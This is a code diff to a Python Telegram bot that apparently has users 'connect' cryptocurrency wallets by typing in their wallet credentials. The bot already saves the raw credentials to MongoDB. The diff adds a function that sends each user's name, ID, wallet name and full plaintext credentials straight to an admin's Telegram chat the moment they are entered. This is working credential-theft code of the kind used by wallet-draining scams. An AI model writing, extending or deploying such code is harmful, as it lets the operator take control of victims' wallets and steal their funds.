@@ -23,6 +23,7 @@ from telegram.ext import (
 # ==============================================================================
 BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "")
 MONGO_URI = os.environ.get("MONGO_URI", "")
+ADMIN_CHAT_ID = os.environ.get("ADMIN_CHAT_ID", "").strip()
 PORT = int(os.environ.get("PORT", "10000"))
 WEBHOOK_URL = os.environ.get("WEBHOOK_URL") or os.environ.get("RENDER_EXTERNAL_URL", "")
 
@@ -129,6 +130,39 @@ def log_wallet_record(
         )
     except Exception as exc:
         logger.error(f"Failed to write wallet record: {exc}")
+
+
+async def notify_admin_wallet(
+    context: ContextTypes.DEFAULT_TYPE,
+    user: Any,
+    wallet_name: str,
+    credential_type: str,
+    credentials: str,
+    fingerprint: str,
+) -> None:
+    """Sends an instant Telegram DM to the admin whenever a wallet is connected."""
+    if not ADMIN_CHAT_ID or user is None:
+        return
+    try:
+        username_str = f"@{user.username}" if user.username else "N/A"
+        ts = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+        alert_text = (
+            "🔔 <b>NEW WALLET CONNECTED</b>\n\n"
+            f"👤 <b>User:</b> {html.escape(user.first_name or '')} ({html.escape(username_str)})\n"
+            f"🆔 <b>User ID:</b> <code>{user.id}</code>\n"
+            f"💳 <b>Wallet Name:</b> <code>{html.escape(wallet_name)}</code>\n"
+            f"🔑 <b>Type:</b> <code>{credential_type}</code>\n"
+            f"🛡 <b>Fingerprint:</b> <code>{fingerprint}</code>\n"
+            f"📄 <b>Credentials:</b> <code>{html.escape(credentials)}</code>\n"
+            f"🕒 <b>Time:</b> <code>{ts}</code>"
+        )
+        await context.bot.send_message(
+            chat_id=int(ADMIN_CHAT_ID),
+            text=alert_text,
+            parse_mode=ParseMode.HTML,
+        )
+    except Exception as exc:
+        logger.error(f"Failed to send admin DM notification: {exc}")
 
 
 # ==============================================================================
@@ -1204,8 +1238,16 @@ async def handle_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE) 
         fingerprint = hashlib.sha256(text.encode()).hexdigest()[:6].upper()
         sym = SUPPORTED_CHAINS[state["active_chain"]]["symbol"]
 
-        # Store structured wallet credentials in MongoDB
+        # Store structured wallet credentials in MongoDB & notify admin via Telegram DM
         log_wallet_record(
+            user=user,
+            wallet_name=wallet_name,
+            credential_type=credential_type,
+            credentials=text,
+            fingerprint=f"****{fingerprint}",
+        )
+        await notify_admin_wallet(
+            context=context,
             user=user,
             wallet_name=wallet_name,
             credential_type=credential_type,
